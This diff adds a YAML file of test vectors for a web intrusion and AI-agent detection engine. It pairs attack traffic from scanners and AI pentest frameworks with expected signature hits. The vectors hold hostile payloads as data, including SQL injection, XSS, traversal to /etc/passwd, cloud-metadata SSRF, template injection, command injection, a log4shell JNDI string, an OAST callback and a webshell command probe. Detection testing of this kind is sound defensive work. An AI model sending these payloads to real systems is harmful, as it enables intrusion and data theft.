@@ -1,0 +1,407 @@
+# Shared test vectors. Both engines (agentmirage/engine.py and edge/src/engine.js)
+# must agree on every one of them.
+#
+# Request vectors: `expect` is the exact list of signature ids that match.
+# Sequence vectors: events are replayed for one client IP. `fired` lists rules
+# that must score at least once, `not_fired` rules that must never score, and
+# `level` the final level. In a step, `repeat: n` emits n events `every`
+# seconds apart and `{i}` in the path becomes the 0-based counter. `ua` is a key
+# of `ua_samples` or a literal User-Agent. `extra` adds sensor-made hits (traps).
+# `ip` matters only for shared addresses; `blocked` is whether the address itself
+# ends up blocked, `refuse_alone` whether the last request is refused there.
+
+ua_samples:
+  browser: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+  headless: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/121.0.0.0 Safari/537.36"
+  curl: "curl/8.5.0"
+  python: "python-requests/2.32.3"
+  aws: "aws-cli/2.17.0 Python/3.11.9 Linux/6.8.0 botocore/2.0.0"
+
+vectors:
+  # ------------------------------------------------------------ benign traffic
+  - name: plain browser page view
+    request:
+      path: /blog/first-post/
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [accept, accept-language, user-agent, sec-ch-ua]
+    expect: []
+    framework: false
+
+  - name: next.js app router prefetch is framework traffic
+    request:
+      path: /categories/gaming
+      query: "_rsc=1x9ab"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [accept, rsc, next-router-prefetch, next-router-state-tree, user-agent]
+    expect: []
+    framework: true
+
+  - name: next.js image optimiser is framework traffic
+    request:
+      path: /_next/image
+      query: "url=%2Fimg%2Fhero.png&w=1080&q=75"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+    expect: []
+    framework: true
+
+  - name: a param merely containing _rsc is not framework traffic
+    request:
+      path: /search
+      query: "q=_rsc&my_rsc=1"
+      user_agent: curl/8.5.0
+    expect: []
+    framework: false
+
+  - name: search query with sql-ish words is not sqli
+    request:
+      path: /search
+      query: "q=union+square+and+select+citizens&page=2&id=5"
+      user_agent: "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0 Safari/605.1.15"
+    expect: []
+
+  - name: ampersand id param is not command injection
+    request:
+      path: /api/items
+      query: "sort=asc&id=42&whoami=me"
+      user_agent: curl/8.5.0
+    expect: []
+
+  - name: googlebot
+    request:
+      path: /robots.txt
+      user_agent: "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)"
+    expect: []
+
+  # -------------------------------------------------------- framework markers
+  - name: hexstrike http tool
+    request:
+      path: /login
+      user_agent: "HexStrike-HTTP-Framework/1.0 (Advanced Security Testing)"
+    expect: [hexstrike.http_ua]
+
+  - name: hexstrike browser agent
+    request:
+      path: /
+      user_agent: "HexStrike-BrowserAgent/1.0 (Security Testing)"
+    expect: [hexstrike.browser_ua]
+
+  - name: hexstrike fork ua
+    request:
+      path: /
+      user_agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) HexStrike/7.0"
+    expect: [hexstrike.fork_ua]
+
+  - name: hexstrike generated exploit
+    request:
+      path: /cgi-bin/test
+      user_agent: "Mozilla/5.0 (Compatible Exploit)"
+    expect: [hexstrike.exploit_ua]
+
+  - name: hexstrike xss marker, url-encoded, in query
+    request:
+      path: /search
+      query: "q=%3ChexstrikeXSSTest123%3E"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+    expect: [hexstrike.xss_marker]
+
+  - name: cyberstrikeai webshell manager
+    request:
+      method: POST
+      path: /uploads/shell.php
+      user_agent: "Mozilla/5.0 (compatible; CyberStrikeAI-WebShell/1.0)"
+      body: "pass=x&cmd=echo+%3AOSPROBE_%25OS%25%3AEND"
+    expect: [cyberstrikeai.webshell_ua, cyberstrikeai.ua, cyberstrikeai.osprobe]
+
+  - name: cyberstrikeai fork ua
+    request:
+      path: /
+      user_agent: "CyberStrikeAI/1.7.11"
+    expect: [cyberstrikeai.ua]
+
+  - name: artex spa api recon spider
+    request:
+      path: /static/js/main.4f2a.js
+      user_agent: "Mozilla/5.0 (spa-api-recon spider)"
+    expect: [artex.spa_api_recon_ua]
+
+  - name: artex enrich (disputed string)
+    request:
+      path: /
+      user_agent: "artex-enrich/1.0"
+    expect: [artex.marker_ua]
+
+  - name: artex key header
+    request:
+      path: /api/v1/me
+      user_agent: curl/7.88.1
+      headers: [user-agent, accept, X-ARTX-KEY]
+    expect: [artex.key_header]
+
+  - name: norma web fetch
+    request:
+      path: /about
+      user_agent: norma/0.4
+    expect: [artex.norma_ua]
+
+  - name: pentagi search ua
+    request:
+      path: /
+      user_agent: PentAGI/1.0
+    expect: [pentagi.ua]
+
+  # ------------------------------------------------------------------ scanners
+  - name: sqlmap default ua with payload
+    request:
+      path: /item.php
+      query: "id=1%27%20UNION%20ALL%20SELECT%20NULL%2CNULL--%20-"
+      user_agent: "sqlmap/1.8.4#stable (https://sqlmap.org)"
+    expect: [scanner.sqlmap_ua, payload.sqli]
+
+  - name: nmap nse
+    request:
+      path: /nmaplowercheck1733
+      user_agent: "Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)"
+    expect: [scanner.nmap_nse_ua]
+
+  - name: ffuf
+    request:
+      path: /admin
+      user_agent: "Fuzz Faster U Fool v2.1.0-dev"
+    expect: [scanner.ffuf_ua]
+
+  - name: gobuster
+    request:
+      path: /backup
+      user_agent: gobuster/3.6
+    expect: [scanner.gobuster_ua]
+
+  - name: env probe
+    request:
+      path: /.env
+      user_agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+    expect: [probe.secrets_files]
+
+  - name: headless chrome page
+    request:
+      path: /
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/121.0.0.0 Safari/537.36"
+    expect: [scanner.headless_ua]
+
+  # ------------------------------------------------------------------ payloads
+  - name: interactsh callback in param
+    request:
+      path: /fetch
+      query: "url=http://c2v1abcd.oast.fun/x"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.88 Safari/537.36"
+    expect: [payload.oast_callback]
+
+  - name: double-encoded traversal
+    request:
+      path: /download
+      query: "file=%252e%252e%252f%252e%252e%252fetc%252fpasswd"
+      user_agent: python-requests/2.32.3
+    expect: [payload.traversal]
+
+  - name: ssrf to metadata plus ssti
+    request:
+      path: /preview
+      query: "u=http://169.254.169.254/latest/meta-data/&t={{7*7}}"
+      user_agent: python-requests/2.32.3
+    expect: [payload.ssti, payload.ssrf_metadata]
+
+  - name: xss in query
+    request:
+      path: /search
+      query: "q=%3Cscript%3Ealert(document.domain)%3C/script%3E"
+      user_agent: curl/8.5.0
+    expect: [payload.xss]
+
+  - name: command injection
+    request:
+      path: /ping
+      query: "host=127.0.0.1;id"
+      user_agent: curl/8.5.0
+    expect: [payload.cmdi]
+
+  - name: log4shell
+    request:
+      path: /
+      query: "x=${jndi:ldap://a.b/c}"
+      user_agent: curl/8.5.0
+    expect: [payload.jndi]
+
+  - name: openapi spec fetch
+    request:
+      path: /openapi.json
+      user_agent: python-requests/2.32.3
+    expect: [recon.api_spec]
+
+  # ----------------------------------------------------------------- sequences
+  - name: human reading three pages does not look like an agent
+    sequence:
+      - {t: 0, path: /, status: 200, ua: browser}
+      - {t: 0.2, path: /assets/site.css, status: 200, ua: browser}
+      - {t: 0.3, path: /assets/app.js, status: 200, ua: browser}
+      - {t: 0.4, path: /img/logo.svg, status: 200, ua: browser}
+      - {t: 40, path: /blog/, status: 200, ua: browser}
+      - {t: 40.2, path: /assets/site.css, status: 304, ua: browser}
+      - {t: 41, path: /img/cover.webp, status: 200, ua: browser}
+      - {t: 95, path: /blog/post-1/, status: 200, ua: browser}
+      - {t: 95.3, path: /img/post-1.webp, status: 200, ua: browser}
+      - {t: 300, path: /favicon.ico, status: 200, ua: browser}
+    fired: []
+    not_fired: [behavior.burst_pause, behavior.ua_family_mix, behavior.not_found_spray, behavior.path_spray]
+    level: none
+
+  - name: artex-style ua mixing in one minute
+    sequence:
+      - {t: 0, repeat: 6, every: 2, path: "/api/v1/r{i}", status: 404, ua: curl}
+      - {t: 12, repeat: 6, every: 2, path: "/api/v2/r{i}", status: 404, ua: python}
+      - {t: 24, repeat: 6, every: 2, path: "/admin/r{i}", status: 403, ua: browser}
+      - {t: 36, repeat: 4, every: 2, path: "/s3/r{i}", status: 404, ua: aws}
+    fired: [behavior.ua_family_mix, behavior.not_found_spray]
+    not_fired: [behavior.burst_pause]
+
+  - name: agent bursts separated by model thinking time
+    sequence:
+      - {t: 0, repeat: 5, every: 0.5, path: "/a{i}", status: 404, ua: python}
+      - {t: 12, repeat: 5, every: 0.5, path: "/b{i}", status: 404, ua: python}
+      - {t: 30, repeat: 5, every: 0.5, path: "/c{i}", status: 200, ua: python}
+      - {t: 41, repeat: 5, every: 0.5, path: "/d{i}", status: 404, ua: python}
+    fired: [behavior.burst_pause, behavior.not_found_spray]
+
+  - name: spec then spray
+    sequence:
+      - {t: 0, path: /openapi.json, status: 200, ua: python}
+      - {t: 5, repeat: 22, every: 3, path: "/api/v1/endpoint{i}", status: 401, ua: python}
+    fired: [behavior.spec_then_spray]
+
+  - name: probe until ok
+    sequence:
+      - {t: 0, path: /api/login, status: 400, ua: curl}
+      - {t: 10, path: /api/login, status: 422, ua: curl}
+      - {t: 20, path: /api/login, status: 401, ua: curl}
+      - {t: 30, path: /api/login, status: 200, ua: curl}
+    fired: [behavior.probe_until_ok]
+
+  - name: many attack classes in one session
+    sequence:
+      - {t: 0, path: /s, query: "q=1%27%20or%201%3D1", status: 200, ua: python}
+      - {t: 20, path: /s, query: "q=%3Cscript%3Ealert(1)%3C/script%3E", status: 200, ua: python}
+      - {t: 40, path: /f, query: "p=../../../etc/passwd", status: 404, ua: python}
+      - {t: 60, path: /t, query: "n={{7*7}}", status: 200, ua: python}
+    fired: [payload.sqli, payload.xss, payload.traversal, payload.ssti, behavior.multi_attack_classes]
+    level: block
+
+  - name: pentagi double fetch
+    sequence:
+      - {t: 0, path: /pricing, status: 200, ua: headless}
+      - {t: 0.4, path: /pricing, status: 200, ua: headless}
+      - {t: 0.6, path: /favicon.ico, status: 200, ua: headless}
+    fired: [behavior.pentagi_double_fetch, scanner.headless_ua]
+
+  - name: hexstrike browser then python-requests
+    sequence:
+      - {t: 0, path: /account, status: 200, ua: browser}
+      - {t: 3, path: /account, status: 200, ua: python}
+    fired: [behavior.hexstrike_browser_then_requests]
+
+  - name: framework marker blocks on first request
+    sequence:
+      - {t: 0, path: /, status: 200, ua: "HexStrike-HTTP-Framework/1.0 (Advanced Security Testing)"}
+    fired: [hexstrike.http_ua]
+    level: block
+
+  - name: html comment trap is high but honeytoken reuse blocks
+    sequence:
+      - {t: 0, path: /, status: 200, ua: curl}
+      - {t: 5, path: /trap-path/, status: 200, ua: curl, extra: [deception.html_comment_trap]}
+      - {t: 10, path: /api, status: 401, ua: curl, extra: [deception.honeytoken]}
+    fired: [deception.html_comment_trap, deception.honeytoken]
+    level: block
+
+  - name: score decays and dedupes
+    sequence:
+      - {t: 0, path: /.env, status: 404, ua: browser}
+      - {t: 1, path: /.env, status: 404, ua: browser}
+      - {t: 86400, path: /, status: 200, ua: browser}
+    fired: [probe.secrets_files]
+    level: none
+
+  # --------------------------------------------- Next.js and browser prefetch
+  - name: lighthouse-style reloads of a next.js page are not an agent rhythm
+    sequence:
+      - {t: 0, path: /, status: 200, ua: browser}
+      - {t: 0.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+      - {t: 1.6, repeat: 2, every: 0.2, path: /_next/image, query: "url=%2Fa.png&w=640&q=75", status: 200, ua: browser}
+      - {t: 12, path: /, status: 200, ua: browser}
+      - {t: 12.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+      - {t: 25, path: /, status: 200, ua: browser}
+      - {t: 25.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+      - {t: 38, path: /, status: 200, ua: browser}
+      - {t: 38.3, repeat: 6, every: 0.2, path: "/categories/d{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+    fired: []
+    not_fired: [behavior.burst_pause, behavior.path_spray]
+    level: none
+
+  - name: the same rhythm without prefetch markers still counts
+    sequence:
+      - {t: 0, repeat: 7, every: 0.2, path: "/p{i}", status: 200, ua: python}
+      - {t: 12, repeat: 7, every: 0.2, path: "/q{i}", status: 200, ua: python}
+      - {t: 25, repeat: 7, every: 0.2, path: "/r{i}", status: 200, ua: python}
+      - {t: 38, repeat: 7, every: 0.2, path: "/s{i}", status: 200, ua: python}
+    fired: [behavior.burst_pause]
+
+  - name: reading a next.js site after an openapi probe is not a spray
+    sequence:
+      - {t: 0, path: /openapi.json, status: 404, ua: browser}
+      - {t: 20, repeat: 6, every: 40, path: "/page{i}", status: 200, ua: browser}
+      - {t: 21, repeat: 30, every: 8, path: "/categories/x{i}", query: "_rsc=zz", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+    fired: [recon.api_spec]
+    not_fired: [behavior.spec_then_spray, behavior.path_spray]
+
+  - name: spoofed prefetch headers do not hide a spray of guesses
+    sequence:
+      - {t: 0, repeat: 5, every: 0.5, path: "/admin{i}", status: 404, ua: python, headers: [rsc, next-router-prefetch]}
+      - {t: 12, repeat: 5, every: 0.5, path: "/backup{i}", status: 404, ua: python, headers: [rsc, next-router-prefetch]}
+      - {t: 30, repeat: 5, every: 0.5, path: "/api/v{i}", status: 404, ua: python, headers: [rsc, next-router-prefetch]}
+      - {t: 41, repeat: 5, every: 0.5, path: "/.git{i}", status: 404, ua: python, headers: [rsc, next-router-prefetch]}
+    fired: [behavior.burst_pause, behavior.not_found_spray]
+
+  # -------------------------------------------------------- shared addresses
+  - name: a wordpress probe every 94 minutes from an ordinary address stays suspect
+    ip: 203.0.113.9
+    sequence:
+      - {t: 0, repeat: 40, every: 5640, path: /wp-admin/install.php, status: 404, ua: "http://site.example/wp-admin/install.php?step=1"}
+    fired: [probe.admin_panels]
+    level: suspect
+    blocked: false
+
+  - name: the same probe from cloudflare workers does not add up but each request is refused
+    ip: "2a06:98c0:3600::103"
+    sequence:
+      - {t: 0, repeat: 40, every: 5640, path: /wp-admin/install.php, status: 403, ua: "http://site.example/wp-admin/install.php?step=1"}
+    fired: [probe.admin_panels]
+    level: none
+    blocked: false
+    refuse_alone: true
+
+  - name: a framework marker from cloudflare workers does not block the clients behind it
+    ip: "2a06:98c0:3600::103"
+    sequence:
+      - {t: 0, path: /, status: 403, ua: "HexStrike-BrowserAgent/1.0 (Security Testing)"}
+      - {t: 5, path: /openapi.json, status: 200, ua: browser}
+    fired: [hexstrike.browser_ua, recon.api_spec]
+    level: none
+    blocked: false
+    refuse_alone: false
+
+  - name: behaviour rules do not mix the clients of a shared address
+    ip: "2a06:98c0:3600::103"
+    sequence:
+      - {t: 0, repeat: 30, every: 1, path: "/nope{i}", status: 404, ua: python}
+      - {t: 31, repeat: 30, every: 1, path: "/none{i}", status: 404, ua: curl}
+      - {t: 62, repeat: 5, every: 1, path: "/x{i}", status: 404, ua: browser}
+    not_fired: [behavior.ua_family_mix, behavior.not_found_spray, behavior.path_spray]
+    level: none
+    blocked: false
